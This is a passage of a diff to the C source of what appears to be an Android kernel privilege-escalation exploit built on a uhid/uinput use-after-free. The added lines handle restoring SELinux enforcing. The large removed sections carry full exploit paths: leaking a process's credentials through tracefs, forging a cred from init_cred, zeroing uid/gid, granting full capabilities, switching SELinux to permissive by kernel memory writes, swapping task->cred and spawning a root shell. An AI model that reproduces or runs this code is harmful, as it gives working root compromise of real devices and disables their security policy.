+                    usleep(10000);
+            }
+            if (h < 0) {
+                printf("[-] armed holder fork failed: %s\n",
+                       strerror(errno));
+                PLOG("armed holder fork failed: %s\n", strerror(errno));
+                oracle_shutdown();
+                (void)restore_enforcing_try();
+                return 1;
+            }
             printf("[+] armed holder pid %d\n", (int)h);
         }
 
@@ -5567,6 +5312,9 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
             }
             if (!pre) {
                 oracle_shutdown();
+                if (selinux_enforce_now() != 1 &&
+                    restore_enforcing_try() != 0)
+                    printf("[-] ksu: enforce restore failed\n");
                 return 1;
             }
 
@@ -5578,7 +5326,7 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
              * selinux_state+0 -- outside the object, into whatever precedes
              * it.  It did not bite on 6.6 (the preceding bytes are padding
              * the kernel never reads), but it is a hard-coded 6.6 offset in a
-             * path the 6.1 profile would take with different geometry.
+             * path older profiles would take with different geometry.
              *
              * The intent is simply "clear enforcing, leave initialized
              * alone": that is one 4-byte store at sel with the enforcing byte
@@ -5616,12 +5364,23 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
             if (!eok) {
                 printf("[-] ksu: permissive window failed\n");
                 oracle_shutdown();
+                if (selinux_enforce_now() != 1 &&
+                    restore_enforcing_try() != 0)
+                    printf("[-] ksu: enforce restore failed\n");
                 return 1;
             }
             /* No pad trigger remains: disarm the system-wide kmem probe
              * before the loader runs. */
             oracle_shutdown();
             kret = ksu_boot_inline(&g_prof, &g_ksu_feat, slide, syms_path);
+            if (selinux_enforce_now() != 1) {
+                printf("[-] ksu: enforcing not restored (enforce=%d)\n",
+                       selinux_enforce_now());
+                if (restore_enforcing_try() != 0)
+                    printf("[-] ksu: enforce restore failed\n");
+                if (kret == 0)
+                    kret = -1;
+            }
             if (kret == 0) {
                 printf("[+] ksu ready\n");
                 return 0;
@@ -5647,877 +5406,18 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
         _exit(2);
         return 1;
     }
-/*
- * tracefs mode [non-mainline]: direct cred/caps writes after a tracefs cred
- * leak.  This is the main-tree endgame; it does not use the forged cred or
- * setcon.  Maintained; the reworked bootstrap+uinput flow measured 5/5 on a
- * clean-boot block.
- */
-static int run_tracefs(struct anchor *a, unsigned long long base,
-                       unsigned long long slide, const struct tool_opts *o)
-{
-    unsigned char *raw = NULL;
-    unsigned long long R = 0;
-    int go = -1, st = -1;
-    pid_t child;
-    uint32_t hello = 0;
-    int win = 0;
-
-    {
-        cpu_set_t set;
-        CPU_ZERO(&set);
-        CPU_SET(o->cpu, &set);
-        if (sched_setaffinity(0, sizeof(set), &set) != 0) {
-            perror("sched_setaffinity");
-            return 1;
-        }
-    }
-    if (trace_prepare() != 0) {
-        fprintf(stderr, "[-] trace prepare failed\n");
-        return 1;
-    }
-    {
-        char sbuf[32];
-        snprintf(sbuf, sizeof sbuf, "%#llx", slide);
-        setenv("CVE99491_SLIDE", sbuf, 1);
-        setenv("CVE99491_SYMS", o->syms_path, 1);
-        /* The ksu-load child reads CVE99491_WORKDIR (see the getenv in main);
-         * the old name had no reader at all, so a custom --workdir never
-         * reached the child. */
-        setenv("CVE99491_WORKDIR", g_prof.ksu_workdir, 1);
-    }
-    child = spawn_wait_child(o->cpu, &go, &st);
-    if (child < 0) {
-        fprintf(stderr, "[-] fork failed\n");
-        return 1;
-    }
-    trace_wr(TR_PATH "/tracing_on", "1");
-    (void)!write(go, "A", 1);
-    usleep(60000);
-    trace_wr(TR_PATH "/tracing_on", "0");
-    raw = malloc(TRACE_BUF_BYTES);
-    if (!raw) {
-        park_on_fail("trace buffer alloc failed");
-        return 1;
-    }
-    {
-        long n = trace_read_cpu(o->cpu, raw, TRACE_BUF_BYTES);
-        if (n > 0)
-            R = trace_cred_ptr(raw, n, (int)child);
-        free(raw);
-        raw = NULL;
-        if (R && read_full(st, &hello, sizeof(hello)) == 0 &&
-            hello == CHILD_HELLO)
-            printf("[+] child %d cred = %#llx (%ld bytes)\n", (int)child, R, n);
-        else
-            printf("[-] cred leak failed (R=%#llx hello=%#x)\n", R, hello);
-    }
-    if (!R || hello != CHILD_HELLO) {
-        fprintf(stderr, "[-] aborting: no child cred\n");
-        kill(child, SIGKILL);
-        waitpid(child, NULL, 0);
-        return 1;
-    }
-    if (spray_setup() < 0) {
-        park_on_fail("spray setup failed");
-        return 1;
-    }
-    /* The endgame writes run over the uinput carrier; create it before the
-     * bootstrap touch UAF so its kmalloc-2k objects cannot race the freed
-     * touch slot. */
-    if (uinput_trigger_open() < 0) {
-        park_on_fail("uinput trigger open failed");
-        return 1;
-    }
-
-    /* Record PARKED before the first 99491 teardown in this mode. */
-    (void)cve99491_parked_mark_in(g_run_dir);
-
-    {
-        /* Bootstrap exactly like real_cred: a fresh oracle-verified pad
-         * reclaim installs the self cell and arms the uinput trigger.  The
-         * tracefs cred leak needs no persistent pad session; after this
-         * point every cred/caps/permissive write goes through uinput, so
-         * no pad report can land on a foreign object. */
-        {
-            struct pchain pa;
-            unsigned long long p0 = base + UHID_OUTQ_OFF;
-            unsigned char buf[4096];
-            int ok = 0;
-
-            memset(&pa, 0, sizeof(pa));
-            pa.a = a;
-            pa.base = base;
-            pa.slide = slide;
-            pa.pad_fd = -1;
-            g_fire_cap = 64;
-            if (pchain_first(&pa, p0, EV_PWR,
-                             (unsigned)((p0 >> 16) & 0xffff),
-                             (int)(p0 >> 32), o->spray_n,
-                             o->spread_ms) < 0)
-                abort_armed_and_park("bootstrap fire failed");
-            for (int i = 0; i < 12 && !ok; i++) {
-                if (pc_write(&pa, base + UHID_HEAD_OFF, 0,
-                             (int)(p0 & 0xffffffff), o->spray_n) < 0)
-                    break;
-                /* Short read only: see the run_real_cred comment. */
-                if (outq_read_n(a, buf, 8) != 0)
-                    continue;
-                ok = *(unsigned long long *)buf == p0;
-            }
-            if (!ok)
-                abort_armed_and_park("self cell install failed");
-            printf("[+] self cell %#llx\n", p0);
-            g_spread_ms = 0;
-            if (g_uin_fd >= 0 && uchain_setup(&pa, slide, o->spray_n) == 0) {
-                g_uchain = 1;
-            } else {
-                abort_armed_and_park("uinput trigger unavailable");
-            }
-        }
-
-        /* ids: the EV_SYN uinput event carries the kernel's 8-byte zero
-         * record at the target; each field is probed before the next. */
-        {
-            struct pchain cp = { .a = a, .base = base, .slide = slide,
-                                 .started = 1 };
-            uint32_t ids[4] = { ~0u, ~0u, ~0u, ~0u };
-
-            if (uchain_re(&cp, R + CR_UID, EV_SYN, SYN_REPORT, 0) < 0)
-                abort_armed_and_park("uid write failed");
-            if (write(go, "p", 1) != 1 ||
-                read_full(st, ids, sizeof(ids)) != 0)
-                abort_armed_and_park("uid probe failed");
-            printf("[*] uid probe: uid=%u euid=%u gid=%u egid=%u\n",
-                   ids[0], ids[1], ids[2], ids[3]);
-        }
-        {
-            struct {
-                unsigned off, idx;
-                const char *name;
-            } fields[4] = {
-                { CR_UID,      0, "uid"  },
-                { CR_UID + 4,  2, "gid"  },
-                { CR_EUID,     1, "euid" },
-                { CR_EUID + 4, 3, "egid" },
-            };
-            struct pchain cp = { .a = a, .base = base, .slide = slide,
-                                 .started = 1 };
-            int ids_ok = 1;
-
-            for (int f = 0; f < 4 && ids_ok; f++) {
-                int ok = 0;
-                for (int attempt = 0; attempt < 6 && !ok; attempt++) {
-                    uint32_t ids[4] = { ~0u, ~0u, ~0u, ~0u };
-
-                    if (uchain_re(&cp, R + fields[f].off, EV_SYN,
-                                  SYN_REPORT, 0) < 0)
-                        break;
-                    if (write(go, "p", 1) != 1 ||
-                        read_full(st, ids, sizeof(ids)) != 0)
-                        break;
-                    printf("[*] %s try %d: uid=%u euid=%u gid=%u egid=%u\n",
-                           fields[f].name, attempt + 1, ids[0], ids[1],
-                           ids[2], ids[3]);
-                    if (ids[fields[f].idx] == 0)
-                        ok = 1;
-                }
-                if (!ok) {
-                    printf("[-] %s did not converge\n", fields[f].name);
-                    ids_ok = 0;
-                }
-            }
-            win = ids_ok;
-            if (win &&
-                uchain_re(&cp, R + CR_SECUREBITS, EV_SYN, SYN_REPORT, 0) < 0)
-                win = 0;
-        }
-        if (!win)
-            abort_armed_and_park("cred writes did not land");
-        printf("[+] child ids zeroed\n");
-
-        /* caps: only cap_bset and cap_permitted need to be written.  At
-         * exec, handle_privileged_root() recomputes pP' from cap_bset and
-         * sets pE' = pP'; with cap_permitted already ~0 the __cap_gained()
-         * downgrade branch is skipped.  A record at T writes the value at
-         * T+4 and {type,code} at T, so the high half goes first and each
-         * pair is verified from the child's status. */
-        {
-            unsigned long long bnd = 0;
-            char probe[256] = "";
-            struct {
-                unsigned off;
-                const char *key;
-                int skip;
-            } phases[2] = {
-                { CR_CAPBSET, "bnd=", 0 },
-                { CR_CAPPRM,  "prm=", 0 },
-            };
-            int caps_ok = 1;
-            struct pchain cp = { .a = a, .base = base, .slide = slide,
-                                 .started = 1 };
-
-            if (write(go, "V", 1) == 1 &&
-                read_line_timeout(st, probe, sizeof(probe), 3000) > 0) {
-                char *pk = strstr(probe, "bnd=");
-
-                bnd = pk ? strtoull(pk + 4, NULL, 16) : 0;
-                printf("[*] caps initial: %s", probe);
-            }
-            phases[0].skip = bnd == CAP_FULL;
-            for (size_t p = 0; p < sizeof(phases) / sizeof(phases[0]); p++) {
-                int ok = 0;
-                if (phases[p].skip) {
-                    printf("[*] caps %s already full\n", phases[p].key);
-                    continue;
-                }
-                for (int attempt = 0; attempt < 12 && !ok; attempt++) {
-                    char line[256] = "";
-                    char *pk;
-                    unsigned long long v;
-
-                    if (uchain_re(&cp, R + phases[p].off, EV_PWR, 0,
-                                  (int)CAP_FULL_HI) < 0 ||
-                        uchain_re(&cp, R + phases[p].off - 4, EV_PWR, 0,
-                                  -1) < 0)
-                        break;
-                    if (write(go, "V", 1) != 1)
-                        break;
-                    if (read_line_timeout(st, line, sizeof(line), 3000) <= 0)
-                        break;
-                    pk = strstr(line, phases[p].key);
-                    v = pk ? strtoull(pk + strlen(phases[p].key), NULL, 16)
-                           : 0;
-                    printf("[*] caps %s try %d: %s", phases[p].key,
-                           attempt + 1, line);
-                    if (v == CAP_FULL)
-                        ok = 1;
-                }
-                printf("[%c] caps %s %s\n", ok ? '+' : '-', phases[p].key,
-                       ok ? "verified" : "did not converge");
-                if (!ok) {
-                    caps_ok = 0;
-                    break;
-                }
-            }
-            printf("[%c] capability set %s\n", caps_ok ? '+' : '-',
-                   caps_ok ? "complete" : "incomplete");
-            if (!caps_ok)
-                abort_armed_and_park("capability set incomplete");
-        }
-
-        /* Open the permissive window before ANY handover.
-         *
-         * Measured on 6.6: a shell-domain child running with uid 0 + full caps
-         * but SELinux enforcing cannot setenforce (write /sys/fs/selinux/enforce
-         * returns rc=1), so late-load.sh could not rmmod the OPLUS guard or
-         * load ksud.  The window is opened with the same single kernel write
-         * the real_cred path uses; the child restores it through selinuxfs
-         * (which succeeds while permissive). */
-        if (o->ksu || getenv("CVE99491_SHELL_CMD")) {
-            int tries = 0;
-
-            if (selinux_off_uchain(a, base, slide, &tries) < 0)
-                abort_armed_and_park("selinux permissive write missed");
-            printf("[+] selinux permissive (selinux_state=%#llx, tries=%d)\n",
-                   slide + SYM_SELINUX_STATE, tries);
-        }
-
-        if (o->ksu) {
-            char rep[160] = "";
-            int status = 0;
-            int ready = 0;
-
-            /* Inline loader: the wait child materialises cap_effective from
-             * the patched permitted set and calls ksu_boot_inline itself. */
-            printf("[+] waking the inline ksu loader (slide=%#llx)\n", slide);
-            (void)!write(go, "K", 1);
-            if (read_line_timeout(st, rep, sizeof rep, 180000) <= 0)
-                fprintf(stderr, "[-] no loader report\n");
-            printf("[*] loader report: %s", rep);
-            if (waitpid(child, &status, 0) == child &&
-                !strncmp(rep, "K 0 ", 4) &&
-                WIFEXITED(status) && WEXITSTATUS(status) == 0)
-                ready = 1;
-            if (ready) {
-                printf("[+] ksu ready\n");
-            } else {
-                printf("[-] ksu failed\n");
-                /* The wait child's inline loader restores Enforcing on its
-                 * own failure paths; if it died early, try here first. */
-                (void)restore_enforcing_try();
-            }
-            {
-                pid_t h = fork();
-                if (h == 0)
-                    park_holder();
-                printf("[+] armed holder pid %d\n", (int)h);
-            }
-            return ready ? 0 : 1;
-        }
-
-        printf("[+] elevating child to /system/bin/sh\n");
-        (void)!write(go, "X", 1);
-        {
-            int status = 0;
-            waitpid(child, &status, 0);
-            printf("[+] child shell exited status=%#x\n", status);
-        }
-        /* Put the policy head back before the enforcing flip: selinux_off_uchain
-         * zeroed enforcing AND initialized AND policycap[0..1], and selinuxfs
-         * can only restore the enforcing bit.  Without this the device runs
-         * with initialized=0 until a reboot. */
-        if (g_abort_armed)
-            (void)sel_restore_head_via_abort_chain();
-        /* Best effort: leave the device enforcing again.  late-load.sh may
-         * already have done it through selinuxfs.  Skip it when the head is
-         * still uninitialized -- enforcing=1 on top of initialized=0 is the
-         * combination that bricks a running system. */
-        if (!g_abort_armed)
-            (void)restore_enforcing_try();
-        else
-            printf("[!] enforcing left at 0 (initialized still 0)\n");
-        {
-            pid_t h = fork();
-            if (h == 0)
-                park_holder();
-            printf("[+] armed holder pid %d\n", (int)h);
-        }
-    }
-    return 0;
-}
-
-/*
- * no-tracefs mode [non-mainline] (internal label: no-tracefs-fakecred).
- * The real_cred read/forgery path, but only task->cred is swapped (no
- * real_cred equalize, no setcon) and the shell/KSU are delivered through
- * fork+exec.  The KSU loader measured a 5/5 clean-boot block.  After the
- * uinput trigger is armed every read/write is uinput-only; a miss is
- * retried and then parks instead of falling back to a blind pad report.
- */
-static int run_no_tracefs_fakecred(struct anchor *a, unsigned long long base,
-                                   unsigned long long slide,
-                                   const struct tool_opts *o)
-{
-    struct pchain pa;
-    unsigned char buf[4096];
-    unsigned char prev[64];
-    unsigned char icred[CVE99491_CRED_MAX];
-    unsigned char name[32];
-    unsigned long long p0 = base + UHID_OUTQ_OFF;
-    unsigned long long offs[8] = { 0 };
-    unsigned long long task = 0, idle = 0, fake;
-    unsigned long long rqv, ic, sel;
-    unsigned long long mark = 0x4d4b4a4cULL;
-    int i, ok = 0;
-
-    memset(&pa, 0, sizeof(pa));
-    pa.a = a;
-    pa.base = base;
-    pa.slide = slide;
-    pa.pad_fd = -1;
-    signal(SIGHUP, SIG_IGN);
-    signal(SIGTERM, SIG_IGN);
-    signal(SIGINT, SIG_IGN);
-    if (pin_cpu(o->cpu) != 0) {
-        perror("sched_setaffinity");
-        return 1;
-    }
-    if (spray_setup() < 0)
-        return 1;
-    g_fire_cap = 64;
-    g_oracle_disable = 1;
-    g_no_pad_fallback = 1;
-    /* Create the uinput trigger before the UAF: its input_dev/absinfo/
-     * evdev allocations are kmalloc-2k and must not race the freed
-     * touch slot. */
-    if (uinput_trigger_open() < 0) {
-        park_on_fail("uinput trigger open failed");
-        return 1;
-    }
-
-    /* Record PARKED before the first fire in this mode. */
-    (void)cve99491_parked_mark_in(g_run_dir);
-
-    /* 1. Bootstrap pinned to the target CPU; no-tracefs never uses the
-     * kmem oracle, only the synchronous teardown free. */
-    if (pchain_first(&pa, p0, EV_PWR, (unsigned)((p0 >> 16) & 0xffff),
-                     (int)(p0 >> 32), o->spray_n, o->spread_ms) < 0)
-        abort_armed_and_park("bootstrap fire failed");
-    for (i = 0; i < 4 && !ok; i++) {
-        if (pc_write(&pa, base + UHID_HEAD_OFF, 0, (int)(p0 & 0xffffffff),
-                     o->spray_n) < 0)
-            break;
-        /* Short read only: see the run_real_cred comment. */
-        if (outq_read_n(a, buf, 8) != 0)
-            continue;
-        ok = *(unsigned long long *)buf == p0;
-    }
-    if (!ok)
-        abort_armed_and_park("self cell install failed");
-    memcpy(prev, buf, sizeof(prev));
-    g_spread_ms = 0;
-    printf("[+] self cell %#llx\n", p0);
-    PLOG("self cell installed\n");
-
-    /* 2. Arm the uinput trigger (no tracefs needed: the walk uses short
-     * pad reads and the grab is verified by a short pad read).  From here
-     * every write must use uinput; a missed arm parks instead of falling
-     * back to a blind pad report. */
-    if (g_uin_fd >= 0 && uchain_setup(&pa, slide, o->spray_n) == 0) {
-        g_uchain = 1;
-    } else {
-        abort_armed_and_park("uinput trigger unavailable");
-    }
-
-    /* 3. __per_cpu_offset[]. */
-    if (read_static(&pa, SYM_PER_CPU_OFFSET + slide, prev, buf, 64,
-                    o->spray_n) < 0)
-        abort_armed_and_park("__per_cpu_offset read failed");
-    for (i = 0; i < 8; i++)
-        offs[i] = *(unsigned long long *)(buf + 8 * i);
-    memcpy(prev, buf, sizeof(prev));
-    if (!is_kptr(SYM_RUNQUEUES + slide + offs[0]))
-        abort_armed_and_park("per-cpu offsets invalid");
-    printf("[+] cpu%d runqueue %#llx\n", o->cpu,
-           SYM_RUNQUEUES + slide + offs[o->cpu]);
-
-    /* 4. init_cred: template for the forgery. */
-    ic = INIT_CRED_ADDR + slide;
-    if (read_static(&pa, ic, prev, buf, CRED_SIZE, o->spray_n) < 0)
-        abort_armed_and_park("init_cred read failed");
-    memcpy(prev, buf, sizeof(prev));
-    memcpy(icred, buf, CRED_SIZE);
-    if (*(uint32_t *)(icred + CR_UID) != 0 ||
-        !is_kptr(*(unsigned long long *)(icred + CR_SECURITY)) ||
-        !is_kptr(*(unsigned long long *)(icred + CR_USER)) ||
-        !is_kptr(*(unsigned long long *)(icred + CR_USER_NS)))
-        abort_armed_and_park("init_cred content unexpected");
-    printf("[+] init_cred security=%#llx user=%#llx ns=%#llx cap=%#llx\n",
-           *(unsigned long long *)(icred + CR_SECURITY),
-           *(unsigned long long *)(icred + CR_USER),
-           *(unsigned long long *)(icred + CR_USER_NS),
-           *(unsigned long long *)(icred + CR_CAP_EFF));
-
-    /* 5. Current task from rq->curr of the pinned CPU. */
-    {
-        cpu_set_t set;
-        CPU_ZERO(&set);
-        CPU_SET(o->cpu, &set);
-        sched_setaffinity(0, sizeof(set), &set);
-    }
-    rqv = SYM_RUNQUEUES + slide + offs[o->cpu];
-    ok = 0;
-    for (i = 0; i < 3 && !ok; i++) {
-        if (read_static(&pa, rqv + RQ_OFF_CURR, prev, buf, 32,
-                        o->spray_n) < 0)
-            continue;
-        task = *(unsigned long long *)buf;
-        idle = *(unsigned long long *)(buf + RQ_OFF_IDLE - RQ_OFF_CURR);
-        if (is_kptr(task) && task != idle) {
-            memcpy(prev, buf, sizeof(prev));
-            ok = 1;
-        }
-    }
-    if (!ok)
-        abort_armed_and_park("rq->curr read failed");
-    printf("[+] task %#llx (idle %#llx)\n", task, idle);
-    PLOG("task=%#llx idle=%#llx\n", task, idle);
-
-    /* 6. SELinux off: eight zero bytes clear enforcing/initialized.  If
-     * selinuxfs is unreadable, verify the state bytes directly.
-     *
-     * Save the head first.  This mode used to leave the device with
-     * enforcing=0 + initialized=0 + policycap[] all zero forever: the
-     * non-ksu branch below forks a shell and parks, never restoring
-     * anything (the old comment claimed the restore lived in the ksu
-     * branch, which App never enters -- it does not pass --ksu).  A
-     * running system whose policy looks "not initialized" floods
-     * unknown-SID messages, system_server dies minutes later, and the
-     * zeroed policycap[] takes vendor audio down on the next userspace
-     * restart.  So: read the three words now, restore them at the end. */
-    sel = SYM_SELINUX_STATE + slide + SEL_ENF_OFF;
-    {
-        unsigned w[3], got = 0;
-        int k;
-
-        g_read_allow_same = 1;
-        for (k = 0; k < 3; k++) {
-            memset(buf, 0, 16);
-            if (read_static(&pa, sel + 4 * k, prev, buf, 4, o->spray_n) == 0) {
-                memcpy(&w[k], buf, 4);
-                got++;
-            } else
-                w[k] = 0xdeadbeefu;
-            /* Keep the stale-window baseline on the selinux words: without
-             * this the next read_static() below compares against whatever
-             * prev held before (the rq->curr bytes), so its stale check
-             * accepts every value and cannot reject a repeat window. */
-            memcpy(prev, buf, 4);
-        }
-        g_read_allow_same = 0;
-        g_sel_orig  = w[0];
-        g_sel_orig2 = w[1];
-        g_sel_orig3 = w[2];
-        printf("[sel] raw = %#x %#x %#x (got %u/3)\n", w[0], w[1], w[2], got);
-        PLOG("sel raw %#x %#x %#x got=%u\n", w[0], w[1], w[2], got);
-        /* Same sanity rule as run_real_cred: every byte of a real head is a
-         * bool.  An implausible read means we may only write word 0 back --
-         * guessing policycap[] is worse than leaving it alone. */
-        {
-            int sane = 1, j;
-            unsigned char *pb = (unsigned char *)w;
-
-            for (j = 0; j < 12; j++)
-                if (pb[j] > 1)
-                    sane = 0;
-            if (w[0] == 0xdeadbeefu || w[1] == 0xdeadbeefu ||
-                w[2] == 0xdeadbeefu)
-                sane = 0;
-            if (!sane) {
-                g_sel_orig_ok = 0;
-                g_sel_word_mask = 1;
-                g_sel_orig  = 0x01010101u;
-                g_sel_orig2 = 0;
-                g_sel_orig3 = 0;
-                printf("[sel] raw implausible -> word0 only, policycap left untouched\n");
-                PLOG("sel raw implausible, mask=1 (word0 only)\n");
-            } else {
-                g_sel_orig_ok = 1;
-                g_sel_word_mask = 7;
-            }
-        }
-        /* Arm the abort path: it restores through the same saved words. */
-        g_abort_pa = &pa;
-        g_abort_sel = sel;
-        g_abort_spray_n = o->spray_n;
-        g_abort_armed = 1;
-    }
-    ok = 0;
-    for (i = 0; i < 4 && !ok; i++) {
-        int ef;
-
-        printf("[step] permissive try %d\n", i + 1);
-        /* Defuzz: +12 of each target is inside selinux_state's policycap /
-         * netlink area, so a plain EV_ABS store is filtered when that dword
-         * is non-zero.  See uchain_abs_defuzz(). */
-        if (nt_write(&pa, sel + 12, EV_ABS, 0, 0) < 0 ||
-            nt_write(&pa, sel + 16, EV_ABS, 0, 0) < 0 ||
-            nt_write(&pa, sel, EV_ABS, 0, 0) < 0 ||
-            nt_write(&pa, sel + 4, EV_ABS, 0, 0) < 0)
-            abort_armed_and_park("selinux uinput write failed");
-        usleep(1000);
-        ef = selinux_enforce_now();
-        if (ef == 0) {
-            ok = 1;
-        } else if (ef < 0) {
-            unsigned char t[8];
-            if (read_static(&pa, sel, prev, t, 8, o->spray_n) == 0) {
-                memcpy(prev, t, sizeof(t));
-                if ((*(unsigned long long *)t & 0xffffffffULL) == 0)
-                    ok = 1;
-            }
-        }
-        PLOG("selinux try %d enforce=%d\n", i + 1, ef);
-    }
-    if (!ok)
-        abort_armed_and_park("selinux_state write did not land");
-    printf("[+] SELinux permissive\n");
-    PLOG("selinux off\n");
-
-    /* 7. Task identity through the comm marker. */
-    {
-        int marked = 0;
-
-        memset(name, 0, sizeof(name));
-        if (prctl(PR_GET_NAME, name, 0, 0, 0) != 0)
-            abort_armed_and_park("cannot read own comm");
-        if (name[0] == 0x16)
-            abort_armed_and_park("comm already carries the marker");
-        for (i = 0; i < 4 && !marked; i++) {
-            memset(name, 0, sizeof(name));
-            if (nt_write(&pa, task + TS_OFF_COMM, EV_PWR,
-                         (unsigned)(mark & 0xffff),
-                         (int)(mark >> 16)) < 0)
-                abort_armed_and_park("comm uinput write failed");
-            usleep(1000);
-            if (prctl(PR_GET_NAME, name, 0, 0, 0) != 0)
-                continue;
-            printf("[*] comm probe %d: %02x %02x %02x %02x\n", i + 1,
-                   name[0], name[1], name[2], name[3]);
-            if (name[0] == 0x16 && name[1] == 0x00)
-                marked = 1;
-        }
-        if (!marked) {
-            abort_armed_and_park("comm marker did not land; "
-                                 "task pointer unverified");
-        }
-    }
-    printf("[+] task pointer verified through comm\n");
-    PLOG("task verified\n");
-
-    /* 8. Forge the cred inside the anchor input_buf. */
-    {
-        unsigned long long usage = 0x70000000ULL;
-        memcpy(g_cred_blob, icred, CRED_SIZE);
-        memcpy(g_cred_blob, &usage, 8);
-        memset(g_cred_blob + CR_RCU_OFF, 0, CR_RCU_SIZE);
-        g_cred_blob_on = 1;
-    }
-    fake = base + UHID_DATA_OFF + C_OFF_FAKE;
-    printf("[+] forged cred %#llx (usage 0x70000000)\n", fake);
-    PLOG("fake cred=%#llx\n", fake);
-
-    /* 9. Swap task->cred. */
-    ok = 0;
-    for (i = 0; i < 5 && !ok; i++) {
-        if (nt_write(&pa, task + TS_OFF_CRED - 2, EV_PWR,
-                     (unsigned)(fake & 0xffff),
-                     (int)((fake >> 16) & 0xffffffff)) < 0)
-            abort_armed_and_park("cred swap uinput write failed");
-        usleep(1000);
-        printf("[*] swap %d: uid=%u gid=%u\n", i + 1,
-               (unsigned)getuid(), (unsigned)getgid());
-        PLOG("swap %d uid=%u gid=%u\n", i + 1, (unsigned)getuid(),
-             (unsigned)getgid());
-        if (getuid() == 0 && getgid() == 0)
-            ok = 1;
-    }
-    if (!ok)
-        abort_armed_and_park("cred swap did not land");
-
-    /* 10. Restore real_cred[6..7] = 0xffff. */
-    {
-        int val = (int)((((unsigned long long)fake & 0xffff) << 16) |
-                        0xffff);
-        for (i = 0; i < 3; i++) {
-            if (nt_write(&pa, task + TS_OFF_REAL_CRED + 6, EV_ABS, 0,
-                         val) < 0)
-                abort_armed_and_park("real_cred repair uinput write failed");
-        }
-    }
-
-    /* 11. Armed holder. */
-    printf("[+] spawning uid-0 shell\n");
-    signal(SIGHUP, SIG_IGN);
-    signal(SIGTERM, SIG_IGN);
-    signal(SIGINT, SIG_IGN);
-    {
-        pid_t h = fork();
-        if (h == 0)
-            park_holder();
-    }
-
-    if (o->ksu) {
-        int kret = -1, eok = 0;
-
-        /* The swap cleared enforcing together with initialized; put
-         * initialized back so selinuxfs and module checks see a live
-         * policy, while keeping enforcing=0. */
-        for (i = 0; i < 5 && !eok; i++) {
-            int enf, rr = -1;
-            unsigned long long low = 0;
-
-            printf("[step] ksu-permissive try %d\n", i + 1);
-            /* Defuzz: see uchain_abs_defuzz(). */
-            if (nt_write(&pa, sel + 12, EV_ABS, 0, 0) < 0 ||
-                nt_write(&pa, sel, EV_ABS, 0, (int)sel_restore_word()) < 0)
-                abort_armed_and_park("ksu live-policy write failed");
-            usleep(1000);
-            enf = selinux_enforce_now();
-            rr = read_static(&pa, sel, prev, buf, 8, o->spray_n);
-            if (rr == 0)
-                low = *(unsigned long long *)buf & 0xffffULL;
-            if (enf == 0 && rr == 0 &&
-                low == (unsigned long long)(sel_restore_word() & 0xffff))
-                eok = 1;
-            printf("[*] ksu state try %d: enforce=%d readrc=%d low=%#llx\n",
-                   i + 1, enf, rr, low);
-            PLOG("ksu state try %d enforce=%d readrc=%d low=%#llx\n",
-                 i + 1, enf, rr, low);
-        }
-        if (!eok) {
-            printf("[-] ksu: live-policy restore failed\n");
-            abort_armed_and_park("ksu live-policy restore failed");
-        }
-        /* NULL outq[0] so releasing the anchor cannot kfree it.  This is
-         * the last outq[0] operation before the loader exec. */
-        {
-            int disarmed = 0;
-
-            for (i = 0; i < 3 && !disarmed; i++) {
-                if (nt_write(&pa, base + UHID_OUTQ_OFF, EV_ABS, 0, 0) == 0 &&
-                    nt_write(&pa, base + UHID_OUTQ_OFF + 4, EV_ABS, 0,
-                             0) == 0)
-                    disarmed = 1;
-            }
-            if (!disarmed)
-                abort_armed_and_park("outq disarm failed");
-            printf("[+] outq disarmed\n");
-        }
-        /* Fork + exec: the child gets a consistent cred/real_cred pair and
-         * the exec commits a normal full-cap cred before finit_module. */
-        {
-            char sbuf[32];
-            pid_t kp, wr;
-            int kst = 0;
-
-            snprintf(sbuf, sizeof sbuf, "%#llx", slide);
-            setenv("CVE99491_SLIDE", sbuf, 1);
-            setenv("CVE99491_SYMS", o->syms_path, 1);
-            kp = fork();
-            if (kp == 0) {
-                execl("/proc/self/exe", "tool", "ksu-load", (char *)NULL);
-                _exit(127);
-            }
-            if (kp < 0) {
-                printf("[-] ksu failed\n");
-                abort_armed_and_park("ksu fork failed");
-            }
-            do {
-                wr = waitpid(kp, &kst, 0);
-            } while (wr < 0 && errno == EINTR);
-            kret = (wr == kp && WIFEXITED(kst) && WEXITSTATUS(kst) == 0)
-                       ? 0 : -1;
-            PLOG("ksu child wait wr=%d kst=%#x kret=%d\n", (int)wr, kst,
-                 kret);
-        }
-        if (kret == 0) {
-            printf("[+] ksu ready\n");
-            fflush(stdout);
-            return 0;
-        }
-        printf("[-] ksu failed\n");
-        abort_armed_and_park("ksu loader failed");
-    }
-
-    /* 12. Put the policy head back.  Without this the non-ksu branch left
-     * enforcing=0 + initialized=0 + policycap[] zeroed for the rest of the
-     * boot (see the save site above).  Words 1 and 2 are only written when
-     * the head was really read back -- g_sel_word_mask gates that.
-     *
-     * Word 0 goes through sel_restore_word(): it clears ONLY the enforcing
-     * byte and sets ONLY the initialized byte on the saved value.  Writing the
-     * saved word verbatim (with enforcing=1) would close the permissive window
-     * before the handover shell runs, and late-load.sh then cannot rmmod the
-     * vendor guard or call ksud -- exactly the failure this mode already had.
-     * real_cred does the same at its step 11. */
-    {
-        unsigned w[3];
-        int k, wrote = 0;
-
-        for (k = 0; k < 3; k++) {
-            int r;
-
-            if (!(g_sel_word_mask & (1u << k)))
-                continue;
-            w[k] = (k == 0) ? sel_restore_word()
-                            : (k == 1) ? g_sel_orig2 : g_sel_orig3;
-            r = uchain_abs_defuzz(&pa, sel + 4 * k, 0, (int)w[k]);
-            if (r < 0)
-                break;
-            wrote++;
-        }
-        /* Only a head that actually went back may disarm the abort path.  A
-         * constant "restored = 1" here let a failed first write disarm the
-         * guard, so the disarm failure below flipped enforcing back on top of
-         * initialized=0 -- the one combination that bricks a running system. */
-        if (wrote > 0) {
-            printf("[*] selinux head restored (%d word%s, mask=%d)\n",
-                   wrote, wrote == 1 ? "" : "s", g_sel_word_mask);
-            PLOG("selinux head restored wrote=%d mask=%d\n", wrote,
-                 g_sel_word_mask);
-            g_abort_armed = 0;
-        } else {
-            printf("[!] selinux head restore FAILED; abort path stays armed\n");
-            PLOG("selinux head restore failed, still armed\n");
-        }
-
-        /* 12-1. Disarm outq[0..1]: uhid_char_release() kfree()s every non-NULL
-         * slot and it still points at the last read target. */
-        {
-            int disarmed = 0;
-
-            for (i = 0; i < 3 && !disarmed; i++) {
